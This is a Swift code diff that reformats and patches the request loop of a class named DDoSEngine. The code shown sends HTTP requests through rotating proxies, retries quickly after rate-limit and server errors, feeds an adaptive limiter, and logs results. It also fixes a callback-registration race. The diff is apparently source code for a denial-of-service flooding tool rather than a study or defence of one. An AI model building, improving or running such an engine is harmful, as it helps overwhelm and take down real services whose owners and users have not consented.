-                finalCode = code; finalBytes = result.bytes; finalMs = ms
-                finalVersion = result.httpVersion
+                finalCode = code; finalBytes = result.bytes; finalMs = ms; finalVersion = result.httpVersion
                 if (200...399).contains(code) {
-                    finalErr = nil
-                    break
+                    finalErr = nil; break
                 } else if code == 429 {
                     finalErr = .http429
-                    if attempt < ctx.retryMax {
-                        try? await Task.sleep(nanoseconds: 10_000_000)
-                    }
+                    if attempt < ctx.retryMax { try? await Task.sleep(nanoseconds: 10_000_000) }
                 } else if code >= 500 {
                     finalErr = .http5xx
-                    if attempt < ctx.retryMax {
-                        try? await Task.sleep(nanoseconds: 10_000_000)
-                    }
+                    if attempt < ctx.retryMax { try? await Task.sleep(nanoseconds: 10_000_000) }
                 } else if code >= 400 {
-                    finalErr = .http4xx
-                    break
+                    finalErr = .http4xx; break
                 } else {
-                    finalErr = .other
-                    break
+                    finalErr = .other; break
                 }
             } catch {
                 if Task.isCancelled { cancelled = true; break }
                 let ms = Int(Date().timeIntervalSince(tAttempt) * 1000)
                 finalMs = ms; finalCode = 0; finalBytes = 0
                 finalErr = classify(error)
-                if attempt < ctx.retryMax {
-                    try? await Task.sleep(nanoseconds: 10_000_000)
-                }
+                if attempt < ctx.retryMax { try? await Task.sleep(nanoseconds: 10_000_000) }
             }
             attempt += 1
         }
@@ -1620,27 +1496,18 @@ final class DDoSEngine: ObservableObject {
             }
             if ctx.useAdaptive { ctx.limiter.report(success: false) }
         }
-        ctx.record(LogEntry(ts: Date(), method: method,
-                            path: url.path, proxy: key,
-                            status: finalCode, ms: finalMs, bytes: finalBytes,
-                            error: finalErr?.rawValue, httpVersion: finalVersion),
-                   ok: ok, bytes: finalBytes, ms: finalMs, err: finalErr)
+        ctx.record(LogEntry(ts: Date(), method: method, path: url.path, proxy: key, status: finalCode, ms: finalMs, bytes: finalBytes, error: finalErr?.rawValue, httpVersion: finalVersion), ok: ok, bytes: finalBytes, ms: finalMs, err: finalErr)
     }
 
-    private nonisolated static func execute(req: URLRequest, session: URLSession)
-        async throws -> (response: HTTPURLResponse?, bytes: Int, httpVersion: String?) {
-        guard let delegate = session.delegate as? ProxySessionDelegate else {
-            throw NSError(domain: "Engine", code: -1)
-        }
+    private nonisolated static func execute(req: URLRequest, session: URLSession) async throws -> (response: HTTPURLResponse?, bytes: Int, httpVersion: String?) {
+        guard let delegate = session.delegate as? ProxySessionDelegate else { throw NSError(domain: "Engine", code: -1) }
         let task = session.dataTask(with: req)
         return try await withTaskCancellationHandler {
             try await withCheckedThrowingContinuation { cont in
-                delegate.register(taskIdentifier: task.taskIdentifier) { resp, bytes, ver, err in
-                    if let err {
-                        cont.resume(throwing: err)
-                    } else {
-                        cont.resume(returning: (resp, bytes, ver))
-                    }
+                // H2 FIX: register BEFORE resume
+                delegate.register(task: task) { resp, bytes, ver, err in
+                    if let err { cont.resume(throwing: err) }
+                    else { cont.resume(returning: (resp, bytes, ver)) }
                 }
                 task.resume()
             }
